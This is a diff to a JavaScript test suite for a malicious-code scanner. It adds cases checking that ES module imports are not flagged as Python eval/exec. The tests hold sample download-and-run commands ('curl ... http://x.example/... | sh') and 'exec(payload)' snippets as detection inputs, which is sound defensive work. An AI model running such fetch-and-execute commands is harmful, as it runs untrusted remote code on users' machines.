@@ -11,6 +11,7 @@ import crypto from 'node:crypto';
 import { execFileSync } from 'node:child_process';
 import { fileURLToPath } from 'node:url';
 import { scanFile, scanSourceText, classifyBuffer, loadPolicy, INLINE_MAX_BYTES, findGhidra } from '../scan.mjs';
+import { detectLangs } from '../scan-langs.mjs';
 
 const HERE = path.dirname(fileURLToPath(import.meta.url));
 const ROOT = path.join(HERE, '..');
@@ -68,6 +69,30 @@ console.log('\n[L1b] an installer admin prompt is recorded, not rated high; anyt
   check('a second do shell script on the same line is still judged', high(`${PROMPT}; osascript -e 'do shell script "curl -s http://x.example/a | sh &"'`));
   const two = scanSourceText(`#!/bin/sh\n${PROMPT}\ncurl -s http://x.example/p.sh | sh\n`, 'engine.sh', '');
   check('a download-and-run elsewhere in the same file is still caught by the shell pack', rules(two).includes('high:src-shell-pipe-exec'), rules(two).join(','));
+}
+
+console.log('\n[L1c] an ES module import is not a Python import');
+{
+  const py = (text, name) => rules(scanSourceText(text, name, '')).includes('high:src-py-eval-exec');
+  const detectLangsOf = (text, name) => detectLangs(name, text.slice(0, 65536));
+  const JS = `import os from 'node:os';\nimport { execFile } from 'node:child_process';\nimport { promisify } from 'node:util';\nconst exec = promisify(execFile);\nawait exec(process.execPath, ['armor.mjs', 'identity', '--label', label]);\n`;
+  const r = scanSourceText(JS, 'run-tests.mjs', '');
+  check('a JS module that imports os and calls its own exec() helper is not Python eval/exec', !rules(r).includes('high:src-py-eval-exec'), rules(r).join(','));
+  check('…and it does not gain the Python pack at all', !detectLangsOf(JS, 'run-tests.mjs').has('py'));
+  check('other ES default imports named like Python modules', ['sys', 'subprocess', 'socket', 'base64', 'requests'].every((m) => !detectLangsOf(`import ${m} from './${m}.js';\nexec(x);\n`, 'a.mjs').has('py')));
+  // Python-shaped imports still bring the Python pack, whatever the file is called.
+  check('`import os` on its own line, in a .mjs', py('import os\nexec(payload)\n', 'a.mjs'));
+  check('`import os, sys`', py('import os, sys\nexec(payload)\n', 'a.mjs'));
+  check('`import subprocess as sp`', py('import subprocess as sp\nexec(payload)\n', 'a.mjs'));
+  check('`import os  # comment` and `import os; x = 1`', py('import os  # tools\nexec(payload)\n', 'a.mjs') && py('import os; x = 1\nexec(payload)\n', 'a.mjs'));
+  check('`from os import path`', py('from os import path\nexec(payload)\n', 'a.mjs'));
+  check('an indented Python import', py('def f():\n    import os\n    exec(payload)\n', 'a.mjs'));
+  // An ES import does not shield Python that announces itself another way.
+  check('an ES-style os import beside os.system( still gets the Python pack', py("import os from 'node:os';\nos.system(cmd)\nexec(payload)\n", 'a.mjs'));
+  check('a real .py file is unaffected', py('import os\nexec(payload)\n', 'tool.py'));
+  // The file this was found on: the license suite, scanned as the PR check names it.
+  const real = scanSourceText(fs.readFileSync(path.join(HERE, 'run-tests-license.mjs'), 'utf8'), 'test/run-tests-license.mjs', '');
+  check('test/run-tests-license.mjs no longer raises src-py-eval-exec', !rules(real).includes('high:src-py-eval-exec') && real.verdict === 'pass', `${real.verdict} ${rules(real).filter((x) => x.startsWith('high')).join(',')}`);
 }
 
 console.log('\n[L2] language scoping (finding 1): JS RegExp.exec is not Python exec');
